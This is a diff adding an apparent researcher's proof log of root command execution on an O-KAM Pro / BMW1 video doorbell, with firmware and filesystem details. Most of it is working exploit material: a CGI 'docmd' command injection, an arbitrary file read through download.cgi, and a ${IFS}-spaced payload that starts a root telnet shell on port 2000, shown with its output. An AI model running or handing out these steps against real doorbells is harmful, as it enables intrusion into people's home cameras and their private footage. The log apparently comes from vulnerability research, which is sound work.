@@ -1,0 +1,71 @@
+O-KAM Pro / BMW1 doorbell — root command execution proof (2026-09-25)
+=====================================================================
+Device: BMW1 doorbell, fw 48.101.170.15, Ingenic T31Z (Linux 3.10.14-Archon)
+Method: trans_cmd_string.cgi?cmd=4000&command=1&docmd=<cmd>   (no flashing)
+
+[1] command execution over the P2P CGI channel
+------------------------------------------------
+$ python3 research/firmware/live_probe.py cgi \
+    "trans_cmd_string.cgi?cmd=4000&command=1&docmd=id>/tmp/okam_id&"
+[00:39:12] connected via direct-accept
+[00:39:12] authenticated (candidate=0, result=0)
+[00:39:12] sent: trans_cmd_string.cgi?cmd=4000&command=1&docmd=id>/tmp/okam_id&
+[00:39:12] command 0x60d1 len=132
+   | result= 0;
+   | var cmd=4000;
+   | var result="ok";
+   | result=0;
+   | var command=1;
+
+[2] read-back of the command's own output (download.cgi, arbitrary file read)
+-----------------------------------------------------------------------------
+$ python3 research/firmware/live_probe.py download /tmp/okam_id okam_id.txt
+[00:39:21] stream magic on channel 6: bb 55 bb 55
+[00:39:21] ch6 start: total_chunks=1 auth=1 name=b'okam_id'
+[00:39:21] download complete: 32 bytes
+$ cat okam_id.txt
+uid=0(vstarcam2017) gid=0(root)
+
+[3] interactive root shell on tcp/2000 (same backdoor, telnetd instead of id)
+------------------------------------------------------------------------------
+docmd = telnetd${IFS}-l${IFS}/bin/sh${IFS}-p${IFS}2000
+(${IFS} is required: a raw space truncates the CGI query at the space)
+
+$ nc <CAMERA_IP> 2000
+~ # id; uname -a
+uid=0(vstarcam2017) gid=0(root)
+Linux Zeratul 3.10.14-Archon #2 PREEMPT Thu Aug 25 16:19:11 CST 2022 mips GNU/Linux
+~ # ps
+  47 vstarcam  9336 S    system_call_daemon
+  50 vstarcam  9332 S    vp_logread
+  51 vstarcam  357m S    {app_main} encoder
+ 196 vstarcam  1440 S    /sbin/getty -L console 115200 vt100
+ 296 vstarcam  1432 S    telnetd -l /bin/sh -p 2000
+ 303 vstarcam  1440 S    /bin/sh
+
+[4] environment facts captured through that shell
+--------------------------------------------------
+/proc/mtd
+  mtd0 00040000 "boot"    mtd1 000a0000 "tag"     mtd2 00280000 "kernel"
+  mtd3 00400000 "rootfs"  mtd4 00060000 "system"  mtd5 00040000 "param"
+  mtd6 00800000 "all"
+
+/proc/mounts (excerpt)
+  rootfs / rootfs rw 0 0                       <- initramfs: changes are RAM only
+  /dev/mtdblock4 /system squashfs ro 0 0       <- contains: modules param version www
+  /dev/mmcblk0p1 /mnt/sda0 vfat rw 0 0         <- the SD card IS mounted,
+                                                  so get_status.cgi's sdtotal=0
+                                                  / record_sd_status=0 is a
+                                                  reporting-layer bug, not a
+                                                  missing card
+ls /addfs -> No such file or directory         <- the /addfs symlink targets
+                                                  (libjzdl.so, libpersonDet_inf.so,
+                                                  libmxu_*) are dangling on this model
+
+Notes
+-----
+* Nothing was written to flash; no OTA/upgrade path was used.
+* The doorbell is battery powered: it sleeps within a minute or two of activity and
+  the RAM-only changes (including the shell) disappear.  Re-send the docmd to get it
+  back.  tools/okam-root shell does exactly that.
+* Full write-up: docs/CGI_DOCMD_ROOT_RCE.md
